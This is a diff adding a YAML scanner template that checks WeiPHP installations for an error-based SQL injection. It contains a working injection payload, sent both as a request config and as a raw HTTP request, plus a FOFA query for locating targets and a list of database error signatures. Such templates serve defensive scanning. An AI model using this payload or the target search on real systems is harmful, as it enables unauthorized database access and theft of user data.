@@ -1,0 +1,92 @@
+Id:
+VulnIde: 'vuln-Tss-0730-2'
+Name: 'W9-3WeiPHP-微信开发平台-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/index.php?s=home/addons/get_package_template&is_stree=1'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      addons[0]=BETWEEN 'a&addons[1][]= AND null or updatexml(1,concat(0x7e,(select user())),1)%23
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】W9-3WeiPHP-微信开发平台-SQL
+
+  漏洞描述：
+
+  weiphp 微信开发平台 _send_by_group、 wp_where、 get_package_template等接口处存在 
+  SQL
+  注入漏洞，攻击者利用此漏洞可获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。
+
+  影响版本：
+
+  weiphp 
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  FOFA：app="WeiPHP"
+
+  漏洞复现:
+
+  payload：
+
+  POST /index.php?s=home/addons/get_package_template&is_stree=1 HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/x-www-form-urlencoded
+  Accept-Encoding: gzip
+  Connection: close
+
+  addons[0]=BETWEEN 'a&addons[1][]= AND null or updatexml(1,concat(0x7e,(select user())),1)%23
+
+  效果图:
+  查询当前用户
+
+  #
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-17556）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
